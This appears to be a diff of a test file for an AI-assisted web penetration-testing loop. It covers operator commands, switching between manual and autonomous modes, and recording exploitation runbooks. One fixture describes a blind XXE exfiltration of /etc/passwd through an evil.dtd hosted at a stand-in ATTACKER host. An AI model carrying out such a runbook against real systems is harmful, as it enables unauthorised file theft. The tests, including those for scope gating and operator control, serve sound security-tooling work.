@@ -181,7 +181,7 @@ def test_two_turn_idle_pause_prompts_operator_and_stops_if_no_reply():
     chat = _Chat(["just thinking out loud, no action", "still musing, no action"])
     prompts = []
     loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=10,
-                         operator_io=lambda p: prompts.append(p) or None)
+                         operator_io=lambda p: prompts.append(p) or None, start_mode="autonomous")
     res = loop.run("http://h.example/")
     assert res["status"] == "idle_paused"
     assert len(prompts) == 1                      # paused and asked the operator once (after 2 idle turns)
@@ -193,7 +193,7 @@ def test_operator_steering_resumes_the_loop():
                   '"limitation":"l","manual_steps":"m"}\n```'])
     steers = ["focus on /product/stock and try an external entity"]
     loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=10,
-                         operator_io=lambda p: steers.pop(0) if steers else None)
+                         operator_io=lambda p: steers.pop(0) if steers else None, start_mode="autonomous")
     res = loop.run("http://h.example/")
     assert len(res["identified_unproven"]) == 1   # steer was incorporated, loop continued to a result
     assert any("/product/stock" in t for t in loop._transcript)
@@ -203,7 +203,7 @@ def test_ask_operator_pauses_immediately():
     chat = _Chat(['```tool\n{"action":"ask_operator","question":"which parameter should I focus on?"}\n```'])
     asked = []
     loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=5,
-                         operator_io=lambda p: asked.append(p) or "stop")
+                         operator_io=lambda p: asked.append(p) or "stop", start_mode="autonomous")
     res = loop.run("http://h.example/")
     assert asked and "which parameter" in asked[0]
     assert res["status"] == "operator_stopped"
@@ -245,6 +245,114 @@ def test_out_of_scope_engine_target_is_rejected_by_the_gate_not_crashed():
     assert not any(e.get("status") == "success"
                    for e in loop.agent.session_mgr.state["autonomous_execution_history"])
     assert res["observations_count"] == 0
+
+
+# ---------------------------------------------------------------------------
+# Part 9: operator control surface (command parser + manual/autonomous)
+# ---------------------------------------------------------------------------
+
+from core.assistant_loop import parse_operator_command
+
+
+def test_parse_slash_commands():
+    assert parse_operator_command("/auto").intent == "auto"
+    assert parse_operator_command("/manual").intent == "manual"
+    assert parse_operator_command("/stop").intent == "stop"
+    assert parse_operator_command("/status").intent == "status"
+    c = parse_operator_command("/run dalfox /search")
+    assert c.intent == "run" and c.tool == "dalfox_scan" and "/search" in c.args
+    h = parse_operator_command("/hunt idor")
+    assert h.intent == "hunt" and h.cls == "idor"
+    f = parse_operator_command("/focus /product/stock")
+    assert f.intent == "focus" and f.target == "/product/stock"
+    assert parse_operator_command("/confirm 1").intent == "confirm"
+
+
+def test_parse_natural_language():
+    assert parse_operator_command("just do recon").intent == "run"
+    assert parse_operator_command("run dalfox on the search param").tool == "dalfox_scan"
+    assert parse_operator_command("use nuclei first").tool == "nuclei_scan"
+    assert parse_operator_command("now hunt IDOR autonomously").intent == "hunt"
+    assert parse_operator_command("now hunt IDOR autonomously").cls == "idor"
+    assert parse_operator_command("focus on /product/stock").intent == "focus"
+    assert parse_operator_command("go find bugs on your own").intent == "auto"
+    assert parse_operator_command("stop").intent == "stop"
+    assert parse_operator_command("what do you think about the stock endpoint?").intent == "chat"
+
+
+def test_default_mode_is_manual_when_operator_present():
+    loop = AssistantLoop(_agent(), _benign_registry(), _Chat([]), operator_io=lambda p: "/stop")
+    assert loop.mode == "manual"
+
+
+def test_headless_run_defaults_to_autonomous():
+    loop = AssistantLoop(_agent(), _benign_registry(), _Chat([]), operator_io=None)
+    assert loop.mode == "autonomous"
+
+
+def test_manual_run_command_executes_one_tool_then_stop():
+    cmds = ["/run http_probe", "/stop"]
+    loop = AssistantLoop(_agent(), _benign_registry(), _Chat([]), advisor=_Advisor(), max_steps=10,
+                         operator_io=lambda p: cmds.pop(0) if cmds else "/stop")
+    res = loop.run("http://h.example/")
+    assert res["status"] == "operator_stopped"
+    assert any("probe-ran" in t for t in loop._transcript)    # the /run actually executed
+
+
+def test_manual_auto_flips_to_autonomous_hunt():
+    cmds = ["/auto"]
+    chat = _Chat(['```tool\n{"action":"record_unproven","vuln_class":"xxe","summary":"s",'
+                  '"limitation":"l"}\n```'])
+    loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=4,
+                         operator_io=lambda p: cmds.pop(0) if cmds else None)
+    res = loop.run("http://h.example/")
+    assert res["final_control_mode"] == "autonomous"
+    assert len(res["identified_unproven"]) == 1               # autonomous turn ran after /auto
+
+
+def test_hunt_command_sets_class_and_goes_autonomous():
+    cmds = ["/hunt xxe"]
+    chat = _Chat(["musing", "musing"])     # no action -> idle pause -> operator_io None -> stop
+    loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=5,
+                         operator_io=lambda p: cmds.pop(0) if cmds else None)
+    loop.run("http://h.example/")
+    assert loop.hunt_class == "xxe" and loop.mode == "autonomous"
+
+
+# ---------------------------------------------------------------------------
+# Part 10: guided-exploitation runbook + operator confirmation
+# ---------------------------------------------------------------------------
+
+def test_record_unproven_emits_full_runbook():
+    chat = _Chat(['```tool\n{"action":"record_unproven","vuln_class":"xxe","summary":"blind xxe",'
+                  '"limitation":"no hosted DTD from sandbox",'
+                  '"infrastructure":"python3 -m http.server 80 on an attacker box",'
+                  '"host_files":"evil.dtd with a parameter entity that exfiltrates /etc/passwd",'
+                  '"request":"POST /product/stock with a DOCTYPE referencing http://ATTACKER/evil.dtd",'
+                  '"callback":"an inbound HTTP GET for evil.dtd, then the file contents in the error"}\n```',
+                  "done."])
+    loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=4)
+    res = loop.run("http://h.example/")
+    item = res["identified_unproven"][0]
+    assert item["runbook"]["infrastructure"] and item["runbook"]["host_files"]
+    assert item["runbook"]["request"] and item["runbook"]["callback"]
+    assert any("EXPLOITATION SETUP RUNBOOK" in t for t in loop._transcript)
+    assert any("follow these steps to confirm" in t for t in loop._transcript)
+
+
+def test_operator_confirm_promotes_unproven_to_proven():
+    # autonomous records an unproven runbook, then (idle pause) the operator confirms it.
+    chat = _Chat(['```tool\n{"action":"record_unproven","vuln_class":"xxe","summary":"blind xxe",'
+                  '"limitation":"no DTD","infrastructure":"interactsh-client","request":"...",'
+                  '"callback":"OOB DNS hit"}\n```',
+                  "nothing more"])
+    replies = ["/confirm 1", "/stop"]
+    loop = AssistantLoop(_agent(), _benign_registry(), chat, advisor=_Advisor(), max_steps=6,
+                         operator_io=lambda p: replies.pop(0) if replies else "/stop",
+                         start_mode="autonomous")
+    res = loop.run("http://h.example/")
+    assert res["proven_findings"] == 1
+    assert res["identified_unproven"][0]["operator_confirmed"] is True
 
 
 if __name__ == "__main__":
